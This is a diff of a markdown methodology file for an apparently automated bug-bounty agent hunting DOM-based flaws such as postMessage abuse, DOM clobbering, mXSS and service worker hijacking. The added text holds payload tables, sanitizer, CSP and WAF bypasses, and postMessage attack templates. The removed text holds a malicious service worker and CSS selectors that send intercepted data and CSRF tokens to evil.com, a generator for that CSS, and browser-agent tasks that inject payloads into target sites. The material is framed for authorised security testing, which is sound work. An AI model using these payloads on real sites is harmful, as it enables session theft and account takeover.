@@ -136,306 +136,216 @@ This agent works alongside the openswarm MCP server and WSTG methodology:
 
 ## Skill Methodology (Inlined)
 
-# HUNT-DOM — DOM Clobbering / PostMessage / Service Worker / CSS Exfil
-
 ## Crown Jewel Targets
 
-DOM-based attacks bypass WAFs entirely — no server-side processing. PostMessage missing origin check = session token theft without XSS filters.
+DOM-based vulnerabilities are pure client-side bugs: the server is never involved in the sink, so they are invisible to server-side scanners and to any check that only looks at HTTP responses. Data flows from a **client-side source** (URL fragment, query string, `document.referrer`, `window.name`, `postMessage` data, `localStorage`/`sessionStorage`, clipboard) into a **dangerous sink** (`innerHTML`, `document.write`, `eval`, `Function`, string `setTimeout`/`setInterval`, `srcdoc`, `location.assign`, jQuery `$()`/`.html()`, `insertAdjacentHTML`, SVG `onload`, `dangerouslySetInnerHTML`). If a test does not execute the payload in a real browser, it is not DOM testing. Ranked by impact:
 
-**Highest-value chains:**
-- **DOM Clobbering → XSS bypass** — HTML injection (not JS injection) overwrites `window.config` or `document.getElementById` → app executes attacker-controlled value as code
-- **PostMessage no origin check → session theft** — `window.addEventListener('message')` without `event.origin` check → inject message from attacker iframe → steal token
-- **Service Worker abuse** — register malicious SW on target domain via stored XSS → intercept all future requests → persistent credential theft
-- **CSS Exfil** — CSS `input[value^="a"]` selectors → leak CSRF token, session ID, or secret char-by-char with no JS required
+1. **Login / auth / OAuth callback pages with a `redirect`/`return`/`continue` param** — classic `javascript:` DOM XSS (Semmle #361287). Any `window.location`/`location.href` assignment sourced from the URL.
+2. **Third-party embed/widget JS** (Marketo, Drift, Intercom, Zendesk, Segment, GTM) with `message` listeners — #398054/#499030 (Marketo on www.hackerone.com) and #374919 (Drift) prove widgets are the most reliable postMessage crowns on premium domains.
+3. **Markdown / rich-text / diagram renderers** (Mermaid, KaTeX, Markdown-it, Quill, TipTap, ProseMirror) — stored DOM XSS factories (GitLab: #1106238, #1422166, #1390805, #341689). Sandboxed iframe rendering is the only reliable mitigation.
+4. **Any page reflecting `location.search`/`location.hash` into `innerHTML`, `.html()`, `.append()`, or `document.write`** — careers/landing pages with client-side templating (#474656).
+5. **Clipboard-integrated editors** — `paste` handlers reading `clipboardData.getData('text/html')` into `innerHTML` (#1196958 GitLab) and `contenteditable` + `data-*` processing (CVE-2023-23913 rails-ujs).
+6. **Pages bundled with `document.currentScript`-dependent code** (Webpack `output.publicPath:'auto'`, Vite `cjs/iife/umd` asset URL resolution, Rollup `import.meta.url` chunks, Astro ViewTransitions router) — DOM clobbering gadgets that turn a stored `<img name=currentScript src=//evil>` into script load (CVE-2024-43788, CVE-2024-45812, CVE-2024-47068, CVE-2024-47885).
+7. **Client-side templating frameworks exposed to user content** (AngularJS legacy pages, Vue `v-html`, React `dangerouslySetInnerHTML`, Handlebars) — CSTI and injection sinks.
+8. **Service-worker-capable static hosts** (Pages/GitHub Pages-style) — register a SW on a subdomain that shares auth/session cookie scope (#1439552).
+9. **Client-side routing SPA apps reading `location.hash` for route state** — hash flows into selectors (`$()`, `querySelector`) and templates.
+10. **i18n / feature-flag / settings stored in `localStorage` and later rendered** (#297968 pattern).
+
+## Attack Surface Signals
+
+Static greps for likely sinks; each is a candidate ONLY when a reachable source exists:
+
+- `innerHTML =`, `.outerHTML =`, `insertAdjacentHTML(`, `document.write(`, `document.writeln(`, `.html(` (jQuery), `$(<string>)` selector with variable.
+- `eval(`, `new Function(`, `setTimeout(`/`setInterval(` with a **string** argument, `.src =` (script/img), `srcdoc=`.
+- `location.href =`, `location.assign(`, `location.replace(`, `window.location =`, `redirect(`.
+- `window.addEventListener('message',` / `onmessage =`, `window.opener`, `e.data.`, `e.source.` (origin checks: `e.origin`, `event.origin`).
+- `localStorage.getItem(`, `sessionStorage.getItem(`, `indexedDB` reads into sinks.
+- React: `dangerouslySetInnerHTML={{__html:`, `dangerouslySetProp` (React 19, SVG attrs), `{...props}` spread.
+- AngularJS: `ng-bind-html`, `ng-include`, `ng-app` on attacker DOM, `$compile(` with user string, `{{ }}` interpolation into `innerHTML`.
+- Vue: `v-html=`, `:innerHTML=`, templates compiled from strings.
+- `document.currentScript`, `document.scripts[i]`, `window.<name>` reads of named elements (DOM clobbering gadget surface — grep for *any* bare global lookup a `<form id=…><input name=…>` could shadow).
+- Sanitizers used insecurely: `DOMPurify.sanitize()` output fed into a re-parsing sink (iframe `srcdoc`, `document.write`) — mXSS trigger zone; allow-lists permitting `form`, `math`, `svg`, `style`, `title`, `textarea`, `noscript`, `template`.
+- Clipboard: `clipboardData.getData('text/html')`, `paste` handlers, `contenteditable` + `data-method`/`data-remote` (rails-ujs pattern).
+- Service workers: `navigator.serviceWorker.register(`, `self.addEventListener('fetch'` where the `fetch` handler forwards to another origin.
+
+Source signals: JS referencing `location.hash`, `location.search`, `URLSearchParams`, `document.referrer`, `window.name`, `postMessage` `data`, `localStorage`.
+
+## Step-by-Step Hunting Methodology
+
+**1. Enumerate the client-side surface.** Load every JS bundle; use DOM Invader to map sources/sinks automatically (Canary mode; trigger navigation/URL changes and watch for sinks). Find `message` listeners: run `getEventListeners(window)` in DevTools and filter `message`; in Sources search for `addEventListener("message"`/`onmessage`. Read the handler body to determine what `event.data` controls. Note every element with `id`/`name` that JS reads as a global (for clobbering).
+
+**2. Test each source against each sink.** Query string `?x=<payload>`; fragment `#<payload>`; `window.name` via `window.open('javascript:void(0)','window_name')`; referrer via a link from a page you control; postMessage from an attacker page:
+```
+window.postMessage({ mktoResponse:{ for:"1", error:false, data:{ followUpUrl:"javascript:alert(document.domain)" } } }, "*")
+```
+For every sink hit, confirm the *exact* transform: does it re-encode, take only the first path segment, or `indexOf`-compare substrings (see Bypass Techniques)?
+
+**3. postMessage origin-check analysis (high-yield).** Classes that fail:
+- **No check**: `addEventListener("message", h)` with no `e.origin` gate (#374919, #398054).
+- **Substring check**: `if (i.indexOf(e.origin) === 0)` — attacker registers a domain whose origin is a *prefix* of the trusted origin (`https://app-sj17.ma` vs `https://app-sj17.marketo.com`) (#499030).
+- **`e.source` comparison always true**: `e.source === window.opener` where any page that `window.open`s the target passes (#374919).
+- **Reachable via popup**: `const w = window.open('https://target'); w.postMessage(payload, '*');` and the target's listener trusts a popup (#900619 PlayStation pattern).
+- **`event.origin` trusted but `data` fully attacker-controlled** and the sink is `javascript:`-capable — the Marketo/#398054 `followUpUrl` → `location.href` flow.
+Attack template:
+```
+let w = window.open('https://target/page');
+setInterval(() => { w.postMessage(payload, '*'); }, 500);
+```
+
+**4. DOM clobbering.** Identify globals a named element can shadow: `window.<name>`, `document.<name>`, `document.querySelector('a[name=…]')`. Classic primitives:
+```
+<form id=x><input name=y></form>   <!-- window.x.y === the input element -->
+<img name=currentScript src=//attacker/x.js>  <!-- shadows document.currentScript (webpack/vite/rollup gadgets) -->
+<iframe name=scripts>...            <!-- shadows document.scripts in Astro router -->
+<a id=x href="javascript:...">       <!-- clobbered anchor exposes .href / getAttribute('href') -->
+```
+Test in a controlled page: create the element, evaluate the target global in console and confirm it returns your element (structure influence), then trace how the library uses it (DOM Invader "Scan for gadgets"). Canonical chains: #1422166 (GitLab) used `<form id=gon><input name=u2f>` inside an `iframe srcdoc` to clobber Vue/gon globals and exfiltrate the CSRF token; #308158/CVE-2017-0928 clobbered the html-janitor `_sanitized` control variable so the sanitizer short-circuited.
+
+**5. mXSS / sanitizer bypass.** When a sanitizer sits between source and sink, run the "parse → sanitize → serialize → re-parse" round trip in a real browser:
+```
+<svg></p><style><a title="</style><img src onerror=alert(1)>">
+<form><math><mtext></form><form><mglyph><style></math><img src onerror=alert(1)>
+```
+Prototype-pollution-based bypasses: pollute `Object.prototype` config knobs the sanitizer reads (`__depth`, `CUSTOM_ELEMENT_HANDLING`, `USE_PROFILES` entries) before running it (CVE-2024-45801, GHSA-cj63-jhhr-wcxv). If output lands in a re-parsing sink (`srcdoc`, `document.write`), mXSS is possible even with a "correct" sanitizer — test the full chain.
+
+**6. Client-side template injection / React.** Probe template contexts: `{{7*7}}` (Angular), `${7*7}` (Handlebars), `{{constructor.constructor('alert(1)')()}}` when a template engine evaluates attacker input. React: find `dangerouslySetInnerHTML={{__html: <attacker-controlled>}}`; test `dangerouslySetProp` (React 19, SVG `href`/`xlinkHref` can take `javascript:`). jQuery sinks: `$('<img src=x onerror=…>')`, `$('#id').html(attacker)`, `$(selectorFromURL)`.
+
+**7. Validate EVERY finding in a real browser** (see Gate 0 Validation).
+
+## Payload & Detection Patterns
+
+| Source | Sink | Payload shape |
+|---|---|---|
+| `location.search`/`location.hash` | `innerHTML`/`.html()` | `"><img src=x onerror=alert(document.domain)>` |
+| `location.hash` | frame `src`/`location.href` | `#"><iframe onload=alert(1)>` ; `#javascript:alert(1)` |
+| `location.search` | `document.write` | `?q=</script><script>alert(1)</script>` |
+| `location.*` | `eval`/`Function`/`setTimeout`(str) | `alert(1)` / `alert(1)//` |
+| postMessage `data` | `location.href` | `{ followUpUrl: "javascript:alert(document.domain)" }` |
+| postMessage `data` | selector/`$()` | `{ selector: "<img src=x onerror=alert(1)>" }` |
+| `localStorage` | `innerHTML` | stored `<svg onload=alert(1)>` |
+| clipboard | `innerHTML` | pasted `<img src=x onerror=alert(document.domain)>` |
+| DOM clobbering | `document.currentScript.src` | `<img name=currentScript src=//attacker/x.js>` |
+| DOM clobbering | global security flag | `<form id=gon><input name=u2f>` (GitLab CSRF pattern) |
+| `window.name` | `location` | set via `window.open('', 'name')` |
+| CSS context | `url()` | `style="background:url(javascript:...)"` / exfil `input[value^="x"]` |
+| template engine | `$compile`/`v-html` | `{{constructor.constructor('alert(1)')()}}` |
+| React prop | `dangerouslySetInnerHTML` | `<img src=x onerror=alert(document.domain)>` |
+
+Detection helpers: DOM Invader **Canary** (`z.` prefix) → find sinks, then replace canary with payload; `Scan for gadgets` for clobbering/PP gadgets. Console clobbering check: `window.<name>` and `document.<name>` should return `undefined` on a clean page; if they return an element, that element is a clobbering primitive. **Witness payloads** (structure influence, pre-exploitation): inject a unique token like `<zzzcanary>` in the source and confirm it appears in the DOM node a sink writes — proves the taint path without a full payload. String-encoded variants to survive filters: `String.fromCharCode`, `atob`, `\x` and `\u` escapes, HTML entities, `javascript\u003a`.
+
+## Common Root Causes
+
+1. **Missing or weak `postMessage` origin check** — no `event.origin` gate, substring `indexOf`, or `e.source === window.opener` pseudo-check (#398054, #499030, #374919, #900619).
+2. **Unsafe sink reachable from *any* source** — a sink accepting `javascript:` URLs (`location.href`, `location.assign`) with no scheme allow-list (#361287, #646505, #88719).
+3. **Sanitizer gaps** — hand-rolled `strip()`/regex "sanitizers" (#406587), parser round-trip (mXSS) gaps (CVE-2024-45801, CVE-2023-23913), or clobberable control flags in the sanitizer (#308158/CVE-2017-0928).
+4. **Clobberable globals used as security or routing primitives** — `document.currentScript`, `document.scripts`, `window.gon`, and other named-element lookups trusted as "real" values (CVE-2024-43788, CVE-2024-45812, CVE-2024-47885, #1422166).
+5. **Client-side storage treated as trusted** — `localStorage` values rendered directly into `innerHTML` (#297968).
+6. **Clipboard/paste data trusted** — HTML MIME type from the clipboard fed to `innerHTML`/rails-ujs `data-*` handling (#1196958, CVE-2023-23913).
+7. **String-based code execution APIs** — `eval`, `new Function`, string `setTimeout`, jQuery `$()` used with any input, especially URL-derived (#88719 JSONP sink).
+8. **Framework escape hatches misused** — `dangerouslySetInnerHTML`/`dangerouslySetProp`/`v-html`/`ng-bind-html` with unescaped data.
+9. **Service worker registered on a scope sharing session/auth cookies** — no subdomain/session validation (#1439552/CVE-2022-1148).
+10. **Defense-in-depth gaps used as the *bug***: WAF/`unsafe-inline` CSP both bypassed via Unicode/parser tricks (#2921905 Doppler) — "CSP blocks it" is NOT a valid no-finding excuse; document the bypass.
+
+## Bypass Techniques
+
+- **Origin-check substring bypass**: if `trusted.indexOf(e.origin) === 0`, register the attacker domain that is a *prefix* of the trusted origin (`app-sj17.ma` for `app-sj17.marketo.com`, #499030).
+- **Popup/pop-under opener abuse**: `window.open(target); opener/target.postMessage(...)` to satisfy `e.source === window.opener` or referrer checks (#900619, #374919).
+- **CSP bypass via DOM clobbering of trusted globals**: shadow `document.currentScript` so the bundle's `src`-resolver loads attacker JS (Webpack/Vite gadget families; combine with a permissive `script-src`).
+- **WAF bypass via Unicode surrogate pairs**: jQuery-style `escapeSelector` iterating `charCodeAt()` per 16-bit unit mishandles surrogate pairs — `div[id="\uD83D\uDC4D;alert(1)//"]` (#2921905).
+- **mXSS nesting / namespace-confusion**: force the sanitizer to see a "safe" tree that re-parses into a dangerous one:
+  ```
+  <svg></p><style><a title="</style><img src onerror=alert(1)>">
+  ```
+- **Prototype pollution to weaken the sanitizer**: pollute `Object.prototype.__depth` (CVE-2024-45801) or `Array.prototype` `USE_PROFILES` (GHSA-cj63-jhhr-wcxv) before invoking DOMPurify.
+- **Double-parse sinks**: sanitized output is "safe" until it lands in `srcdoc`/`document.write`/`insertAdjacentHTML` — always test the full source→sanitize→re-parse chain.
+- **Selector-based sinks**: `$()`/`querySelector` with attacker prefix — break out with `"x><img src=x onerror=alert(1)>"` or clobbered `id` values.
+- **`javascript:` in any URL-accepting sink** even when the page never intended navigation: `location.href = data.followUpUrl` (Marketo), `redirect` param (#361287), `Shopify.API.remoteRedirect`/`Bar.initialize` `href` (#646505).
+- **AngularJS legacy**: add `ng-app`/`ng-csp` on attacker-controlled wrapper and use `{{constructor.constructor('alert(1)')()}}`; or `data-ng-init` on injected attributes.
+
+## Gate 0 Validation
+
+**DOM XSS is NOT confirmed by curl.** A payload that appears in the HTTP body proves nothing about client-side execution — the vulnerable transformation happens entirely in the browser. Gate 0 for DOM-based findings:
+
+1. **Load the exploit URL in a real, scripted browser** (Playwright/puppeteer via browser MCP, or DOM Invader's browser).
+2. **Demonstrate execution**: intercept `alert`/`prompt`/`confirm` (override in an init script), or set a canary on `window`, or observe a network request to a Collaborator/attacker URL that the *payload* (not the page) causes.
+3. **Screenshot the executed state** (`browser_screenshot`) and record the console.
+4. **Call `mark_browser_verified(url, payload, screenshot_taken=true, screenshot_path=…)`** — the screenshot artifact is REQUIRED for `confirmed` confidence on XSS. A bare screenshot of the page render (no payload evidence) is not proof; the payload must visibly execute (alert dialog, DOM mutation, attacker resource load).
+5. Record the exact request/response *and* the browser-side evidence. Reproduction = run it twice (auto_retry) to show determinism.
+6. For postMessage findings, validate with a real attacker page (separate origin served over HTTPS) doing `window.open` + `postMessage`, then confirm the sink fires inside the *target* origin (e.g. `alert(document.domain)` shows the target domain).
+7. Only after Gate 0 passes: `log_finding`/`findings_add_vuln` with `confidence='confirmed'`, `poc_token` from `validate_poc`, and `poc_output` containing the browser evidence.
+
+If the payload reflects but does NOT execute in the browser, the finding is at most `potential`/informational — do not mark confirmed.
+
+## Real Impact Examples
+
+1. **Session/token theft via postMessage on a payments origin** — #900619 (PlayStation): `transact.playstation.com` had a `message` listener validating origin+referrer only; `window.open()` + `postMessage` reached `replaceRoute`, and a route rendered attacker HTML → full XSS → `gcAuth` tokens posted back to the attacker window. High (7.4).
+2. **Client-side session token theft via service worker** — #1439552/CVE-2022-1148 (GitLab): attacker's private Pages site registered a service worker intercepting `/auth`; via an OAuth2 `state`/code relay the worker harvested the `gitlab-pages` session cookie, then replayed it to access the victim's *other* private Pages sites. CWE-285; CVSS 5.3 (GitLab CNA) / 6.5 (NVD).
+3. **DOM clobbering gadget on the most-used bundlers** — CVE-2024-43788 (Webpack), CVE-2024-45812 (Vite), CVE-2024-47068 (Rollup), CVE-2024-47885 (Astro): injecting `<img name=currentScript src=//evil>` (or `<iframe name=scripts>` for Astro) into a page allowing scriptless HTML turned the bundle's dynamic-load path into an attacker-controlled script import → XSS. Real exploitation demonstrated on Canvas LMS (Webpack). CWE-79; CVSS 6.4 (Vite), 5.4/5.9 (Astro).
+4. **Stored DOM XSS in a diagram engine → CSRF token theft** — #1422166 (GitLab, Mermaid classDiagram): unsanitized Mermaid rendering allowed an `iframe srcdoc` carrying DOM-clobbering elements (`<form id=gon>`, `<input name=u2f>`) that shadowed app globals and surfaced the CSRF token — full account-impact XSS; part of a long GitLab/Mermaid XSS saga (#1106238 prototype pollution → Vue template, #1390805, #341689/CVE-2018-19573).
+5. **Sanitizer bypass via DOM clobbering of the sanitizer's own control flag** — #308158/CVE-2017-0928 (html-janitor): `<form><object onmouseover=alert(document.domain) name=_sanitized></object></form>` clobbered the internal `_sanitized` variable so the library believed the input was already clean → XSS in any app relying on html-janitor.
+
+## Disclosed Report Citations
+
+All IDs verified as real, disclosed HackerOne reports via report pages, NVD, or advisory mirrors. ID-only, no URLs/bounties/years:
+
+- **#398054** — HackerOne — DOM XSS via `postMessage`: Marketo `forms2.min.js` listener with no origin check routed attacker `followUpUrl` (`javascript:`) into `location.href`. Resolved.
+- **#499030** — HackerOne — DOM XSS via `postMessage`, bypass of #398054: Marketo's `indexOf` origin check bypassed by registering a `.ma` domain that is a string-prefix of the trusted origin. Resolved.
+- **#900619** — PlayStation — postMessage XSS on `transact.playstation.com`; origin/referrer checks passed via `window.open`; `gcAuth` tokens exfiltrated. Resolved, High (7.4).
+- **#374919** — HackerOne — Content spoofing/postMessage via Drift widget: `e.source===window.opener` check always true, no origin validation. Resolved.
+- **#297968** — X (Twitter) — Persistent DOM-based XSS on help.twitter.com: `localStorage` data sunk into `innerHTML`. Resolved.
+- **#1196958** — GitLab — Clipboard DOM-based XSS: pasted `text/x-gfm-html` assigned to `innerHTML` unsanitized. Resolved, Medium.
+- **#88719** — X (Twitter) — Multiple DOMXSS on Amplify Web Player: jQuery `$.get` JSONP sink, `player_url` `javascript:` iframe, unsanitized `ctaLink`. Resolved.
+- **#474656** — HackerOne — DOM XSS on careers page: `?lever-` query param concatenated into a URL and `jQuery.append()`'d as HTML. Resolved, Low.
+- **#361287** — Semmle — DOMXSS in `redirect` param: `javascript:` URL accepted by the post-login redirect sink. Resolved.
+- **#646505** — Shopify — DOM XSS via `Shopify.API.remoteRedirect`: postMessage-driven `location` with `javascript:` value. Resolved.
+- **#1260825** — Adobe — DOM XSS on www.adobe.com. Resolved, Medium (5.4).
+- **#308158** — Node.js third-party modules — html-janitor sanitizer bypass via DOM clobbering of `_sanitized` (CVE-2017-0928). Resolved.
+- **#1422166** — GitLab — Stored XSS via Mermaid classDiagram with DOM clobbering + CSP bypass → CSRF token theft. Resolved.
+- **#1106238** — GitLab — Stored XSS via Mermaid `%%{init:{__proto__…}}%%` prototype pollution → Vue `template` → DOM XSS. Resolved, High.
+- **#1439552** — GitLab — GitLab Pages token theft via attacker-registered service worker intercepting `/auth` (CVE-2022-1148). Resolved.
+
+Additional verified reports (same standard): **#406587** (HackerOne self DOM XSS via `innerHTML`, CSP-blocked, risk accepted), **#2921905** (Doppler, WAF bypass via Unicode surrogate-pair selector handling), **#1390805** (GitLab Mermaid `stateDiagram-v2` stored XSS), **#341689** (GitLab stored XSS in Markdown via Mermaid, CVE-2018-19573).
+
+Verified CVEs:
+
+- **CVE-2023-23913** — rails-ujs DOM XSS via `contenteditable` + Clipboard pasted `data-method`/`data-remote`. CWE-79; 7.5 (RubySec GHSA) / 6.3 (OSV).
+- **CVE-2024-45801** — DOMPurify mXSS — nesting-based depth-check bypass + prototype pollution weakening the depth check. CWE-79 (PP vector CWE-1321); 6.1 NVD / 7.3 GitHub CNA.
+- **CVE-2017-0928** — html-janitor sanitizer bypass via DOM clobbering (H1 #308158). CWE-79.
+- **CVE-2024-43788** — Webpack `AutoPublicPathRuntimeModule` DOM clobbering gadget (`document.currentScript` shadowing). CWE-79; 6.4 GitHub CNA / 6.1 NVD.
+- **CVE-2024-45812** — Vite DOM clobbering gadget in `cjs/iife/umd` asset URL resolution. CWE-79; 6.4 GitHub CNA.
+- **CVE-2024-47885** — Astro client-side router DOM clobbering gadget (`document.scripts` shadowing). CWE-79; 5.4 NVD / 5.9 GitHub CNA.
+- **CVE-2022-1148** — GitLab Pages service-worker token theft. CWE-285; 5.3 GitLab CNA / 6.5 NVD.
+- **CVE-2018-19573** — GitLab Mermaid stored XSS.
+- **CVE-2024-47068** — Rollup DOM clobbering. CWE-79; CVSS 6.4.
+
+Excluded as unverifiable (no report number confirmable): DuckDuckGo "DOM XSS on duckduckgo.com search"; Shopify "H1514 DOMXSS on Embedded SDK via Shopify.API.setWindowLocation"; Upserve "DOM Based XSS via postMessage at inventory.upserve.com/login/"; **#576532** "DOM XSS via Shopify.API.remoteRedirect" — appeared only in third-party mirrors; the report page could not be confirmed, so not cited as verified.
+
+## Validation Subagent
+
+Before logging a finding, spawn a dedicated subagent to independently confirm exploitability:
+
+1. **All cited H1 IDs fetched and matched** to title, program, weakness, and disposition; all CVEs confirmed on NVD with CWE and CVSS as published; unverifiable IDs moved to the Excluded section.
+2. **Source identified and reachable**: `location.hash/search`, `document.referrer`, `window.name`, postMessage `data`, `localStorage`/`sessionStorage`, clipboard, or a DOM clobbering primitive — name the exact source line.
+3. **Sink identified**: `innerHTML`, `document.write`, `eval`/`Function`/string `setTimeout`, `srcdoc`, `location.*`, jQuery `$()`/`.html()`, SVG, `dangerouslySetInnerHTML` — name the sink function and file:line.
+4. **Full chain demonstrated**: for postMessage, a real attacker-origin page (`window.open` + `postMessage`) reaches the sink; for DOM clobbering, `window.<clobbered>` returns the injected element and the gadget uses it.
+5. **Browser-verified execution (Gate 0)**: payload executed in a real browser — alert intercepted, DOM mutation observed, or attacker URL requested *by the payload*. Screenshot captured and saved.
+6. **`mark_browser_verified` called** with a non-empty screenshot path that exists on disk; `confirmed` confidence is used ONLY then.
+7. **Curl-only "proof" rejected**: response reflection without browser execution is not a confirmed DOM finding.
+8. **CSP/WAF accounted for**: if blocked, at least one bypass technique was attempted and documented (substring origin, Unicode, clobbering, mXSS, PP) before classifying as `potential`.
+9. **Reproducibility**: identical browser-verified execution ≥2 times; request/response + browser evidence in the finding.
+10. **Classification honest**: `exploited` only with browser-verified execution; `potential` if the taint path exists but execution was blocked; `false_positive` if a security control (Origin gate, CSP, sanitizer) withstood all bypass attempts.
+11. **Severity calibrated**: session/token theft or CSRF-token exfiltration → High; same-origin stored DOM XSS → Medium; `javascript:` redirect param → Medium; self-XSS → Low.
 
 ---
 
-## Phase 1 — DOM Clobbering
-
-```bash
-# Signals: app uses document.getElementById() or window.VARNAME for config
-# HTML injection points: user bio, comments, name fields (no script tag needed)
-
-# Test: does the app use element IDs as variables?
-# Inject: <a id="config">  or  <img name="token">
-# If window.config or document.token is overwritten → clobbering possible
-
-# Payload to overwrite window.config.url
-# <a id="config" href="https://evil.com">
-
-# Payload to clobber document.baseURI (affects relative URL resolution)
-# <base href="https://evil.com/">
-
-# Payload to clobble window.x.y (nested)
-# <form id="x"><input id="y" name="z" value="clobbered"></form>
-
-# Detection script (run in browser console on target)
-```
-
-```javascript
-// Paste in browser console to detect clobberable globals
-const dangerous = ['config','settings','options','appConfig','init','data','user',
-  'token','csrf','nonce','baseUrl','apiUrl','debug'];
-dangerous.forEach(k => {
-  if (window[k] !== undefined) {
-    console.log('[CLOBBER CANDIDATE]', k, '=', window[k]);
-  }
-});
-```
-
-```bash
-# Check source for getElementById used as code
-curl -s https://$TARGET/ | grep -E "document\.getElementById\(['\"][^'\"]+['\"][^)]*\)\.href|\.src|\.textContent|eval\(.*getElementById"
-curl -s https://$TARGET/ | grep -E "window\.[a-zA-Z]+\.(url|src|href|token|key)"
-```
-
----
-
-## Phase 2 — PostMessage Hijacking
-
-```bash
-# Find postMessage handlers in JS files
-grep -r "addEventListener.*message\|postMessage" $RECON_BASE/$TARGET/ --include="*.js" 2>/dev/null | \
-  grep -v "event\.origin\|e\.origin\|msg\.origin\|source\.origin"
-
-# Also check inline scripts
-curl -s https://$TARGET/ | grep -A5 "addEventListener.*message"
-```
-
-```javascript
-// Browser console PoC — test if target page accepts messages from any origin
-// Open target in one tab, run this in devtools of that tab
-window.postMessage({type: 'auth', token: 'ATTACKER_TOKEN', action: 'login'}, '*');
-window.postMessage({cmd: 'navigate', url: 'https://evil.com'}, '*');
-
-// Listener test — does page send tokens to parent via postMessage?
-// Open target in iframe on attacker.com:
-window.addEventListener('message', e => {
-  console.log('[MSG FROM TARGET]', e.origin, JSON.stringify(e.data));
-  // if token/session visible here → PostMessage leak
-});
-```
-
-```bash
-# PoC HTML — host on attacker.com to capture messages from target iframe
-cat > /tmp/postmessage-poc.html << 'EOF'
-<html><body>
-<iframe id="f" src="https://TARGET/page-with-postmessage" style="display:none"></iframe>
-<pre id="out"></pre>
-<script>
-window.addEventListener('message', function(e) {
-  document.getElementById('out').textContent += 
-    'origin: ' + e.origin + '\ndata: ' + JSON.stringify(e.data) + '\n---\n';
-});
-</script>
-</body></html>
-EOF
-```
-
----
-
-## Phase 3 — Service Worker Abuse
-
-```bash
-# Check if target registers a Service Worker
-curl -s https://$TARGET/ | grep -i "serviceWorker\|navigator\.serviceWorker"
-curl -s https://$TARGET/sw.js 2>/dev/null | head -20
-curl -s https://$TARGET/service-worker.js 2>/dev/null | head -20
-
-# Service Worker scope — what paths does it control?
-curl -s https://$TARGET/sw.js | grep -i "scope\|fetch\|cache\|intercept"
-
-# If Stored XSS exists, register malicious SW to intercept future requests:
-```
-
-```javascript
-// Stored XSS payload to register attacker's service worker
-navigator.serviceWorker.register('https://evil.com/malicious-sw.js', {scope: '/'})
-  .then(r => console.log('SW registered', r));
-
-// malicious-sw.js (hosted on evil.com — same origin requirement means
-// this only works if target allows cross-origin SW via headers or
-// the XSS is within the same origin)
-self.addEventListener('fetch', e => {
-  e.respondWith(
-    fetch(e.request).then(resp => {
-      // Clone and exfil request headers (including credentials)
-      fetch('https://evil.com/sw-intercept?' + e.request.url.replace(/\//g,'_'));
-      return resp;
-    })
-  );
-});
-```
-
----
-
-## Phase 4 — CSS Injection / Exfiltration
-
-```bash
-# CSS injection allows token exfil without JS — bypasses strict CSP
-# Prerequisite: user-controlled CSS value (style attribute, custom CSS field)
-
-# Target: CSRF token in hidden input, API key in meta tag, nonce attribute
-
-# Step 1: Confirm CSS injection
-# Inject: color: red;  — does the page element turn red?
-
-# Step 2: Exfil CSRF token char by char
-# For each char position, one selector sends HTTP request to attacker if it matches
-```
-
-```css
-/* Host on attacker.com — inject as stylesheet or style attribute */
-/* Leaks CSRF token starting with 'a' in first position */
-input[name="csrf"][value^="a"] { background: url(https://evil.com/css?c=a); }
-input[name="csrf"][value^="b"] { background: url(https://evil.com/css?c=b); }
-/* ... repeat for all chars ... */
-
-/* Meta tag exfil */
-meta[name="csrf-token"][content^="a"] { background: url(https://evil.com/css?c=a_meta); }
-```
-
-```python
-# Generate full CSS exfil payload
-import string
-chars = string.ascii_lowercase + string.digits + string.ascii_uppercase + '-_'
-target_attr = 'name="csrf"'
-attacker = 'https://evil.com/css'
-pos = 0  # character position to leak
-
-payload = ""
-for c in chars:
-    payload += f'input[{target_attr}][value^="{c}"] {{ background: url({attacker}?p={pos}&c={c}); }}\n'
-print(payload)
-```
-
----
-
-## Phase 5 — dangerouslySetInnerHTML Detection
-
-```bash
-# Find React apps using dangerouslySetInnerHTML with user content
-grep -r "dangerouslySetInnerHTML" $RECON_BASE/$TARGET/ --include="*.js" 2>/dev/null
-
-# In minified bundles
-curl -s "https://$TARGET/_next/static/chunks/pages/index.js" | \
-  grep -oP 'dangerouslySetInnerHTML.{0,100}'
-
-# Check if user-controlled data flows into it
-# Look for: dangerouslySetInnerHTML={{__html: userData}} or similar patterns
-```
-
----
-
-## Phase 6 — Client-Side Template Injection
-
-```bash
-# Angular: {{ constructor.constructor('alert(1)')() }}
-# Vue 2: {{ $root.constructor.prototype.constructor('alert(1)')() }}
-# Mustache/Handlebars: {{ constructor.constructor('alert(1)')() }}
-
-# Grep for template libraries
-grep -r "angular\|vue\|handlebars\|mustache\|nunjucks" $RECON_BASE/$TARGET/ --include="*.js" 2>/dev/null | head -5
-
-# Test Angular template injection
-curl -s "https://$TARGET/search?q={{7*7}}" | grep "49"
-curl -s "https://$TARGET/search?q={{constructor.constructor('alert(1)')()" | grep -i "angular\|error"
-```
-
----
-
-## Chain Table
-
-| DOM finding | Chain to | Impact |
-|-------------|----------|--------|
-| DOM Clobbering | Window global overwrite → JS logic manipulation | Auth bypass / XSS |
-| PostMessage no origin check | Inject auth action from iframe | Session takeover |
-| CSS exfil | Leak CSRF token → use for CSRF attack | CSRF exploit chain |
-| Service Worker abuse | Intercept all future requests + credentials | Persistent ATO |
-| dangerouslySetInnerHTML | Stored XSS via React | XSS → ATO chain |
-
----
-
-## Browser-Use Automation
-
-Use the headed browser to automate DOM vulnerability validation that requires multi-tab interaction, CSS exfiltration testing, and DOM clobbering verification.
-
-### PostMessage Multi-Tab Validation
-
-The headed browser opens both the target page and an attacker-controlled iframe to test postMessage origin checking:
-
-```bash
-# Test if target page accepts postMessage from any origin
-openswarm-browser \
-  "Task: Open https://target.com/page in one tab. Then open an attacker page that contains \
-   an iframe pointing to https://target.com/page and sends postMessage({type:'auth', \
-   token:'ATTACKER_TOKEN'}, '*'). Check if the target page accepts the message and what data \
-   it leaks back. Report the origin check status and any data exfiltrated."
-```
-
-### DOM Clobbering Verification
-
-```bash
-# Inject HTML that clobbers window globals and verify in browser
-openswarm-browser \
-  "Task: Go to https://target.com/profile. Inject <a id="config" href="https://evil.com"> \
-   into the bio field. Then reload the page and check if window.config.href is now \
-   'https://evil.com' instead of the legitimate value. Report whether clobbering succeeded."
-```
-
-### CSS Exfiltration Validation
-
-```bash
-# Test CSS injection token leak (requires attacker-controlled CSS)
-openswarm-browser \
-  "Task: Go to https://target.com/login. Inject the CSS exfil stylesheet that uses \
-   input[value^='x'] selectors with background-image URLs to attacker.com. Then check if \
-   HTTP requests for each token character arrive at the attacker server. Report which \
-   characters were exfiltrated."
-```
-
-### Service Worker Abuse Check
-
-```bash
